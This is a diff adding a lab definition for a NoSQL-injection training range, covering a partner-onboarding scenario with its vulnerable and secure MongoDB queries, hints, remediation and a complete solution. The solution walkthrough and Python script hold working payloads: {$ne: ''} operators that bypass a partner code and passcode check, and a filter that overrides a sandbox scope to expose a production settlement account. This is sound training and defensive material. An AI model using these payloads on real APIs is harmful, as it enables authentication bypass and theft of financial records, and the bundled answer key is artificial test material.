@@ -1,0 +1,132 @@
+# REST-INS-02: Partner onboarding to production. Lab data for the NoSQLi Range academy.
+id: REST-INS-02
+order: 53
+title: Partner onboarding to production
+category: rest-api
+technique: json-api
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Insane
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-287
+  - CWE-639
+chain_techniques:
+- auth
+- json-api
+summary: 'Partner onboarding (footer: Partner with us) looks up the partner code and passcode with operators allowed, so a pending application
+  opens without either. Its integration kit hands out a sandbox key, and the sandbox order search spreads the JSON filter after its
+  own scope.'
+scenario: 'Carriers join NexaMart2 through partner onboarding: a partner code and a six-digit passcode, sent by email, open the integration
+  kit and a sandbox to build against. Northbound Freight''s application is pending. Its production records include the account NexaMart2
+  pays settlements into.'
+objective: Read Northbound Freight's production settlement account.
+application:
+  feature: Partner onboarding, the integration kit and the sandbox order search
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: partnerCode and otp (onboarding), filter (sandbox search)
+  other_parameters:
+  - X-Sandbox-Key
+  query_context: 'Filter values of partnerCode and otp in partner_applications.findOne; filter spread after { environment: ''sandbox'',
+    partnerId } in partner_orders.find'
+  start: /
+query:
+  vulnerable: |-
+    db.partner_applications.findOne({ partnerCode: { $ne: "" }, otp: { $ne: "" }, status: "pending" })
+    db.partner_orders.find({ environment: "production", partnerId: "northbound" })   // { environment: "sandbox", partnerId, ...filter }
+  secure: |-
+    db.partner_applications.findOne({ partnerCode: { $eq: "NBF-1234" }, status: "pending" })   // then the passcode compared in the shop
+    db.partner_orders.find({ environment: "sandbox", partnerId: "northbound", status: { $eq: "delivered" } })
+learning_objectives:
+- Follow a page's script to the API it calls.
+- Bypass a two-factor style lookup with operators.
+- Override a server-side scope with keys of a JSON filter that is spread after it.
+prerequisites:
+- AUTH-01 and API-02 help.
+- A browser's developer tools. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: no account is needed'
+completion:
+  rule: target_documents_returned
+  condition: The sandbox order search returned Northbound Freight's production settlement account.
+  evidence: The shop reports the ids of the orders the search returned; the validator compares them with the settlement record.
+reset:
+  procedure: Rebuilds nm2_lab_restins02 with a new partner code, passcode, sandbox key and settlement account. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/api-hard.js (region NM2:REST-INS-02 secure, openApplication, sandboxOrders)
+  summary: The partner code and passcode are strings of the documented shape and the passcode is compared in the shop. The sandbox search
+    takes status and orderRef only, compared with $eq, and the server sets the sandbox scope.
+code:
+  region: NM2:REST-INS-02
+  vulnerable: services/shop/src/vulnerable/restins02-onboarding.js
+  secure: services/shop/src/features/api-hard.js
+source_to_sink:
+- 'Way in: the footer link Partner with us opens /partners/join; /static/js/partner-join.js posts to /api/v2/partners/onboarding/session.'
+- 'Step 1 (auth, REST): partnerCode and otp → partner_applications.findOne({ partnerCode, otp, status: ''pending'' }) → an onboarding
+  session.'
+- 'Step 2 (page): /partners/join/kit, shown only to an onboarding partner, has the sandbox key and the order search API.'
+- 'Step 3 (json-api, REST): filter of POST /api/v2/partners/sandbox/orders/search → find({ environment: ''sandbox'', partnerId, ...filter
+  }) → production orders and the settlement account.'
+root_cause: Query values taken from JSON without type checks, and a server scope placed before client keys in an object spread, so the
+  client's keys win.
+remediation:
+- Type-check the partner code and passcode, find by code with $eq and compare the passcode in the application, with attempt limits.
+- Allow-list filter fields and set scope fields last, on the server; better, query sandbox data from a separate collection or database.
+- Keep settlement accounts out of collections a partner integration can query.
+hints:
+- The footer has a way in for new partners. What does its page send?
+- Neither the partner code nor the passcode has to be a string.
+- The kit's sandbox search takes order fields as its filter. Which field decides sandbox or production?
+solution:
+  walkthrough:
+  - text: 'The footer link Partner with us opens /partners/join. Its script posts the partner code and passcode as JSON:'
+    code: curl -s http://127.0.0.1:8680/static/js/partner-join.js
+  - text: 'On /partners/join, in the browser where you launched the lab, open the developer console and send operators instead of strings
+      (auth, REST). A pending application opens and the browser keeps the session:'
+    code: |-
+      fetch('/api/v2/partners/onboarding/session', {method: 'POST', headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({partnerCode: {$ne: ''}, otp: {$ne: ''}})}).then(r => r.json()).then(console.log)
+  - text: 'Open /partners/join/kit: Northbound Freight''s integration kit shows the sandbox key and the sandbox order search.'
+    code: 'Sandbox key: sbx_…'
+  - text: 'The filter is spread after the sandbox scope, so environment replaces it (json-api, REST):'
+    code: 'curl -s -H ''X-Sandbox-Key: sbx_…'' -H ''Content-Type: application/json'' -d ''{"filter":{"environment":"production"}}''
+      http://127.0.0.1:8680/api/v2/partners/sandbox/orders/search'
+  - text: 'The production orders come back with the settlement account and the lab is solved. In the secure build the onboarding lookup
+      refuses objects (400). The complete solution script:'
+    code: |-
+      # REST-INS-02 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      # 1. /partners/join (footer: Partner with us) posts to this API; operators open the pending application
+      r = s.post(SHOP + "/api/v2/partners/onboarding/session", json={"partnerCode": {"$ne": ""}, "otp": {"$ne": ""}})
+      print(r.status_code, r.text)
+      if not (r.ok and r.json().get("ok")):
+          sys.exit("the onboarding session was not opened")
+      # 2. the integration kit, only shown to an onboarding partner, has the sandbox key and the order search API
+      kit = s.get(SHOP + "/partners/join/kit").text
+      key = re.search(r"sbx_[0-9a-f]{24}", kit).group(0)
+      # 3. the filter's keys are spread after the sandbox scope, so "environment" replaces it
+      r = s.post(SHOP + "/api/v2/partners/sandbox/orders/search", headers={"X-Sandbox-Key": key},
+                 json={"filter": {"environment": "production"}})
+      print(r.status_code, r.text[:300])
+      accounts = [o for o in r.json().get("orders", []) if o.get("settlementAccount")] if r.ok else []
+      if not accounts:
+          sys.exit("no production settlement account")
+      print("settlement account:", accounts[0]["settlementAccount"])
+database_notes: 'In { environment: ''sandbox'', partnerId, ...filter } a later key replaces an earlier one of the same name, so { "environment":
+  "production" } replaces the scope. { $ne: "" } matches any string, so the first pending application is returned.'
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-INS-02-vulnerable]
